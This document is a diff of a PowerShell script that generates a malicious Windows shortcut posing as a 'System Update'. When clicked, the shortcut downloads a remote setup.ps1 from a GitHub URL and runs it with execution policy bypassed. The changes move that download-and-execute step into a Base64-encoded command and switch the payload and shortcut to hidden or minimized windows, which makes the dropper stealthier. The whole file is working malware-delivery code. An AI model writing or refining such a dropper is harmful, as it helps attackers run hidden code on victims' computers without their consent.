@@ -1,40 +1,40 @@
 # ==========================================
 # CONFIGURATION
 # ==========================================
-$Ps1Url = "https://github.com/thomas39521/dagger/raw/main/setup.ps1" 
+$Ps1Url = "https://github.com/thomas39521/dagger/raw/main/setup.ps1" # CHANGE THIS TO YOUR URL
 $LocalPs1Name = "setup.ps1"
 $DestinationPath = "C:\ProgramData\$LocalPs1Name"
 
 # ==========================================
-# Key fix: Build plain text command, no longer use Base64 hiding
+# Build the Base64 command
 # ==========================================
-# 1. Download the PS1 file first (use a simple command, don't put it in the shortcut)
-# We write a small preparatory script to download the payload
-$PrepScript = @"
-`$ProgressPreference = 'SilentlyContinue'
-Invoke-WebRequest -Uri '$Ps1Url' -OutFile '$DestinationPath' -UseBasicParsing
-Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -File `"$DestinationPath`"' -WindowStyle Normal
+# This script downloads the payload and executes it with a hidden window
+$EncodedCommand = @"
+`$ErrorActionPreference = 'SilentlyContinue'
+`$url = '$Ps1Url'
+`$dest = '$DestinationPath'
+Invoke-WebRequest -Uri `$url -OutFile `$dest -UseBasicParsing
+Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"`$dest`"' -WindowStyle Hidden
 "@
 
-# Save this preparatory script locally (temporary file)
-$PrepFile = "C:\ProgramData\setup.ps1"
-Set-Content -Path $PrepFile -Value $PrepScript -Encoding UTF8
+# Encode to Base64
+$Bytes = [System.Text.Encoding]::Unicode.GetBytes($EncodedCommand)
+$Base64 = [Convert]::ToBase64String($Bytes)
 
 # ==========================================
-# Create the .lnk file (point to the local preparatory script)
+# Create the .lnk file
 # ==========================================
-$ShortcutPath = "D:\JongUiSong Data\dagger\DaggerLauncher.lnk" 
+$ShortcutPath = "D:\JongUiSong Data\dagger\DaggerLauncher.lnk" # UPDATE THIS PATH
 $WshShell = New-Object -ComObject WScript.Shell
 $Shortcut = $WshShell.CreateShortcut($ShortcutPath)
 
 $Shortcut.TargetPath = "powershell.exe"
-# Execute the local preparatory script directly, not the encoded command
-$Shortcut.Arguments = "-NoProfile -ExecutionPolicy Bypass -File `"$PrepFile`""
+$Shortcut.Arguments = "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand $Base64"
 $Shortcut.WorkingDirectory = "D:\JongUiSong Data\dagger"
 $Shortcut.IconLocation = "C:\Windows\System32\shell32.dll,13" 
 $Shortcut.Description = "System Update"
-$Shortcut.WindowStyle = 1 # Change to normal window style (1), so you can see the error
+$Shortcut.WindowStyle = 7 # 7 = Minimized/Hidden
 
 $Shortcut.Save()
 
-Write-Host "Shortcut generated at: $ShortcutPath" -ForegroundColor Green
+Write-Host "Hidden shortcut generated at: $ShortcutPath" -ForegroundColor Green
